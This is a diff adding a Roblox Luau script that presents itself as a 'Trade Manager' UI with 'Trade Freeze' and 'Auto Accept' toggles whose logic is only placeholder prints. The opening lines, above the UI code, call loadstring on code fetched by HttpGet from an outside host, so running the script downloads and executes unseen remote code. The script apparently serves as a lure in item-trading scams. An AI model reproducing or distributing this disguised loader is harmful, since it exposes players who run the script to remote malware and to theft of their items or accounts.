@@ -1,0 +1,375 @@
+ID="3cae2b51-647b-4057-b720-d56d9bd4bf19";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+-- Trade Management UI Script for Roblox
+-- Place this in StarterPlayerScripts or ServerScriptService
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- Variables for functionality
+local tradeFreezeEnabled = false
+local autoAcceptEnabled = false
+
+-- Create ScreenGui
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "TradeManagerUI"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+-- Main Frame
+local mainFrame = Instance.new("Frame")
+mainFrame.Name = "MainFrame"
+mainFrame.Size = UDim2.new(0, 320, 0, 200)
+mainFrame.Position = UDim2.new(0.5, -160, 0.5, -100)
+mainFrame.BackgroundColor3 = Color3.fromRGB(25, 25, 35)
+mainFrame.BorderSizePixel = 0
+mainFrame.Parent = screenGui
+
+-- Add corner radius
+local mainCorner = Instance.new("UICorner")
+mainCorner.CornerRadius = UDim.new(0, 12)
+mainCorner.Parent = mainFrame
+
+-- Add drop shadow effect
+local shadow = Instance.new("Frame")
+shadow.Name = "Shadow"
+shadow.Size = UDim2.new(1, 6, 1, 6)
+shadow.Position = UDim2.new(0, -3, 0, -3)
+shadow.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+shadow.BackgroundTransparency = 0.8
+shadow.BorderSizePixel = 0
+shadow.ZIndex = mainFrame.ZIndex - 1
+shadow.Parent = mainFrame
+
+local shadowCorner = Instance.new("UICorner")
+shadowCorner.CornerRadius = UDim.new(0, 12)
+shadowCorner.Parent = shadow
+
+-- Title Bar
+local titleBar = Instance.new("Frame")
+titleBar.Name = "TitleBar"
+titleBar.Size = UDim2.new(1, 0, 0, 40)
+titleBar.Position = UDim2.new(0, 0, 0, 0)
+titleBar.BackgroundColor3 = Color3.fromRGB(35, 35, 50)
+titleBar.BorderSizePixel = 0
+titleBar.Parent = mainFrame
+
+local titleCorner = Instance.new("UICorner")
+titleCorner.CornerRadius = UDim.new(0, 12)
+titleCorner.Parent = titleBar
+
+-- Fix title bar corners (only top corners)
+local titleFix = Instance.new("Frame")
+titleFix.Size = UDim2.new(1, 0, 0, 12)
+titleFix.Position = UDim2.new(0, 0, 1, -12)
+titleFix.BackgroundColor3 = Color3.fromRGB(35, 35, 50)
+titleFix.BorderSizePixel = 0
+titleFix.Parent = titleBar
+
+-- Title Text
+local titleText = Instance.new("TextLabel")
+titleText.Name = "TitleText"
+titleText.Size = UDim2.new(1, -50, 1, 0)
+titleText.Position = UDim2.new(0, 15, 0, 0)
+titleText.BackgroundTransparency = 1
+titleText.Text = "Trade Manager"
+titleText.TextColor3 = Color3.fromRGB(255, 255, 255)
+titleText.TextScaled = true
+titleText.TextXAlignment = Enum.TextXAlignment.Left
+titleText.Font = Enum.Font.GothamBold
+titleText.Parent = titleBar
+
+-- Exit Button
+local exitButton = Instance.new("TextButton")
+exitButton.Name = "ExitButton"
+exitButton.Size = UDim2.new(0, 30, 0, 30)
+exitButton.Position = UDim2.new(1, -35, 0, 5)
+exitButton.BackgroundColor3 = Color3.fromRGB(220, 50, 50)
+exitButton.BorderSizePixel = 0
+exitButton.Text = "×"
+exitButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+exitButton.TextScaled = true
+exitButton.Font = Enum.Font.GothamBold
+exitButton.Parent = titleBar
+
+local exitCorner = Instance.new("UICorner")
+exitCorner.CornerRadius = UDim.new(0, 6)
+exitCorner.Parent = exitButton
+
+-- Content Frame
+local contentFrame = Instance.new("Frame")
+contentFrame.Name = "ContentFrame"
+contentFrame.Size = UDim2.new(1, -20, 1, -50)
+contentFrame.Position = UDim2.new(0, 10, 0, 45)
+contentFrame.BackgroundTransparency = 1
+contentFrame.Parent = mainFrame
+
+-- Trade Freeze Toggle
+local tradeFreezeFrame = Instance.new("Frame")
+tradeFreezeFrame.Name = "TradeFreezeFrame"
+tradeFreezeFrame.Size = UDim2.new(1, 0, 0, 35)
+tradeFreezeFrame.Position = UDim2.new(0, 0, 0, 10)
+tradeFreezeFrame.BackgroundTransparency = 1
+tradeFreezeFrame.Parent = contentFrame
+
+local tradeFreezeLabel = Instance.new("TextLabel")
+tradeFreezeLabel.Name = "Label"
+tradeFreezeLabel.Size = UDim2.new(0.7, 0, 1, 0)
+tradeFreezeLabel.Position = UDim2.new(0, 0, 0, 0)
+tradeFreezeLabel.BackgroundTransparency = 1
+tradeFreezeLabel.Text = "Trade Freeze"
+tradeFreezeLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+tradeFreezeLabel.TextScaled = true
+tradeFreezeLabel.TextXAlignment = Enum.TextXAlignment.Left
+tradeFreezeLabel.Font = Enum.Font.Gotham
+tradeFreezeLabel.Parent = tradeFreezeFrame
+
+local tradeFreezeToggle = Instance.new("Frame")
+tradeFreezeToggle.Name = "Toggle"
+tradeFreezeToggle.Size = UDim2.new(0, 60, 0, 25)
+tradeFreezeToggle.Position = UDim2.new(1, -60, 0, 5)
+tradeFreezeToggle.BackgroundColor3 = Color3.fromRGB(60, 60, 70)
+tradeFreezeToggle.BorderSizePixel = 0
+tradeFreezeToggle.Parent = tradeFreezeFrame
+
+local tradeFreezeCorner = Instance.new("UICorner")
+tradeFreezeCorner.CornerRadius = UDim.new(0, 12)
+tradeFreezeCorner.Parent = tradeFreezeToggle
+
+local tradeFreezeButton = Instance.new("TextButton")
+tradeFreezeButton.Name = "Button"
+tradeFreezeButton.Size = UDim2.new(0, 21, 0, 21)
+tradeFreezeButton.Position = UDim2.new(0, 2, 0, 2)
+tradeFreezeButton.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+tradeFreezeButton.BorderSizePixel = 0
+tradeFreezeButton.Text = ""
+tradeFreezeButton.Parent = tradeFreezeToggle
+
+local tradeFreezeButtonCorner = Instance.new("UICorner")
+tradeFreezeButtonCorner.CornerRadius = UDim.new(0, 10)
+tradeFreezeButtonCorner.Parent = tradeFreezeButton
+
+-- Auto Accept Toggle
+local autoAcceptFrame = Instance.new("Frame")
+autoAcceptFrame.Name = "AutoAcceptFrame"
+autoAcceptFrame.Size = UDim2.new(1, 0, 0, 35)
+autoAcceptFrame.Position = UDim2.new(0, 0, 0, 55)
+autoAcceptFrame.BackgroundTransparency = 1
+autoAcceptFrame.Parent = contentFrame
+
+local autoAcceptLabel = Instance.new("TextLabel")
+autoAcceptLabel.Name = "Label"
+autoAcceptLabel.Size = UDim2.new(0.7, 0, 1, 0)
+autoAcceptLabel.Position = UDim2.new(0, 0, 0, 0)
+autoAcceptLabel.BackgroundTransparency = 1
+autoAcceptLabel.Text = "Auto Accept"
+autoAcceptLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+autoAcceptLabel.TextScaled = true
+autoAcceptLabel.TextXAlignment = Enum.TextXAlignment.Left
+autoAcceptLabel.Font = Enum.Font.Gotham
+autoAcceptLabel.Parent = autoAcceptFrame
+
+local autoAcceptToggle = Instance.new("Frame")
+autoAcceptToggle.Name = "Toggle"
+autoAcceptToggle.Size = UDim2.new(0, 60, 0, 25)
+autoAcceptToggle.Position = UDim2.new(1, -60, 0, 5)
+autoAcceptToggle.BackgroundColor3 = Color3.fromRGB(60, 60, 70)
+autoAcceptToggle.BorderSizePixel = 0
+autoAcceptToggle.Parent = autoAcceptFrame
+
+local autoAcceptCorner = Instance.new("UICorner")
+autoAcceptCorner.CornerRadius = UDim.new(0, 12)
+autoAcceptCorner.Parent = autoAcceptToggle
+
+local autoAcceptButton = Instance.new("TextButton")
+autoAcceptButton.Name = "Button"
+autoAcceptButton.Size = UDim2.new(0, 21, 0, 21)
+autoAcceptButton.Position = UDim2.new(0, 2, 0, 2)
+autoAcceptButton.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+autoAcceptButton.BorderSizePixel = 0
+autoAcceptButton.Text = ""
+autoAcceptButton.Parent = autoAcceptToggle
+
+local autoAcceptButtonCorner = Instance.new("UICorner")
+autoAcceptButtonCorner.CornerRadius = UDim.new(0, 10)
+autoAcceptButtonCorner.Parent = autoAcceptButton
+
+-- Status Text
+local statusText = Instance.new("TextLabel")
+statusText.Name = "StatusText"
+statusText.Size = UDim2.new(1, 0, 0, 30)
+statusText.Position = UDim2.new(0, 0, 1, -35)
+statusText.BackgroundTransparency = 1
+statusText.Text = "Ready"
+statusText.TextColor3 = Color3.fromRGB(100, 200, 100)
+statusText.TextScaled = true
+statusText.TextXAlignment = Enum.TextXAlignment.Center
+statusText.Font = Enum.Font.Gotham
+statusText.Parent = contentFrame
+
+-- Added credits text at the bottom of the UI
+local creditsText = Instance.new("TextLabel")
+creditsText.Name = "CreditsText"
+creditsText.Size = UDim2.new(1, 0, 0, 15)
+creditsText.Position = UDim2.new(0, 0, 1, -15)
+creditsText.BackgroundTransparency = 1
+creditsText.Text = "Credits....by Copper Script"
+creditsText.TextColor3 = Color3.fromRGB(120, 120, 120)
+creditsText.TextSize = 10
+creditsText.TextXAlignment = Enum.TextXAlignment.Center
+creditsText.Font = Enum.Font.Gotham
+creditsText.Parent = contentFrame
+
+-- Animation Functions
+local function animateToggle(toggle, button, enabled)
+    local toggleInfo = TweenInfo.new(0.3, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+    local buttonInfo = TweenInfo.new(0.3, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+    
+    if enabled then
+        -- Move to right (ON position)
+        local toggleTween = TweenService:Create(toggle, toggleInfo, {
+            BackgroundColor3 = Color3.fromRGB(50, 150, 50)
+        })
+        local buttonTween = TweenService:Create(button, buttonInfo, {
+            Position = UDim2.new(1, -23, 0, 2),
+            BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        })
+        toggleTween:Play()
+        buttonTween:Play()
+    else
+        -- Move to left (OFF position)
+        local toggleTween = TweenService:Create(toggle, toggleInfo, {
+            BackgroundColor3 = Color3.fromRGB(60, 60, 70)
+        })
+        local buttonTween = TweenService:Create(button, buttonInfo, {
+            Position = UDim2.new(0, 2, 0, 2),
+            BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+        })
+        toggleTween:Play()
+        buttonTween:Play()
+    end
+end
+
+-- Toggle Functions
+local function toggleTradeFreeze()
+    tradeFreezeEnabled = not tradeFreezeEnabled
+    animateToggle(tradeFreezeToggle, tradeFreezeButton, tradeFreezeEnabled)
+    
+    if tradeFreezeEnabled then
+        statusText.Text = "Trade Freeze: ON"
+        statusText.TextColor3 = Color3.fromRGB(200, 100, 100)
+        -- Add your trade freeze logic here
+        print("Trade Freeze Enabled")
+    else
+        statusText.Text = "Trade Freeze: OFF"
+        statusText.TextColor3 = Color3.fromRGB(100, 200, 100)
+        -- Add your trade unfreeze logic here
+        print("Trade Freeze Disabled")
+    end
+end
+
+local function toggleAutoAccept()
+    autoAcceptEnabled = not autoAcceptEnabled
+    animateToggle(autoAcceptToggle, autoAcceptButton, autoAcceptEnabled)
+    
+    if autoAcceptEnabled then
+        statusText.Text = "Auto Accept: ON"
+        statusText.TextColor3 = Color3.fromRGB(100, 100, 200)
+        -- Add your auto accept logic here
+        print("Auto Accept Enabled")
+    else
+        statusText.Text = "Auto Accept: OFF"
+        statusText.TextColor3 = Color3.fromRGB(100, 200, 100)
+        -- Add your auto accept disable logic here
+        print("Auto Accept Disabled")
+    end
+end
+
+-- Exit Function
+local function exitUI()
+    local fadeInfo = TweenInfo.new(0.3, Enum.EasingStyle.Quart, Enum.EasingDirection.Out)
+    local fadeTween = TweenService:Create(mainFrame, fadeInfo, {
+        Size = UDim2.new(0, 0, 0, 0),
+        Position = UDim2.new(0.5, 0, 0.5, 0)
+    })
+    
+    fadeTween:Play()
+    fadeTween.Completed:Connect(function()
+        screenGui:Destroy()
+    end)
+end
+
+-- Button Hover Effects
+local function addHoverEffect(button, hoverColor, normalColor)
+    button.MouseEnter:Connect(function()
+        local hoverTween = TweenService:Create(button, TweenInfo.new(0.2), {
+            BackgroundColor3 = hoverColor
+        })
+        hoverTween:Play()
+    end)
+    
+    button.MouseLeave:Connect(function()
+        local leaveTween = TweenService:Create(button, TweenInfo.new(0.2), {
+            BackgroundColor3 = normalColor
+        })
+        leaveTween:Play()
+    end)
+end
+
+-- Connect Events
+tradeFreezeButton.MouseButton1Click:Connect(toggleTradeFreeze)
+autoAcceptButton.MouseButton1Click:Connect(toggleAutoAccept)
+exitButton.MouseButton1Click:Connect(exitUI)
+
+-- Add hover effects
+addHoverEffect(exitButton, Color3.fromRGB(255, 70, 70), Color3.fromRGB(220, 50, 50))
+
+-- Make UI draggable
+local dragging = false
+local dragStart = nil
+local startPos = nil
+
+titleBar.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        dragging = true
+        dragStart = input.Position
+        startPos = mainFrame.Position
+    end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+    if dragging and input.UserInputType == Enum.UserInputType.MouseMovement then
+        local delta = input.Position - dragStart
+        mainFrame.Position = UDim2.new(
+            startPos.X.Scale,
+            startPos.X.Offset + delta.X,
+            startPos.Y.Scale,
+            startPos.Y.Offset + delta.Y
+        )
+    end
+end)
+
+UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        dragging = false
+    end
+end)
+
+-- Entrance Animation
+mainFrame.Size = UDim2.new(0, 0, 0, 0)
+mainFrame.Position = UDim2.new(0.5, 0, 0.5, 0)
+
+local entranceInfo = TweenInfo.new(0.5, Enum.EasingStyle.Back, Enum.EasingDirection.Out)
+local entranceTween = TweenService:Create(mainFrame, entranceInfo, {
+    Size = UDim2.new(0, 320, 0, 200),
+    Position = UDim2.new(0.5, -160, 0.5, -100)
+})
+
+entranceTween:Play()
+
+print("Trade Manager UI Loaded Successfully!")
+
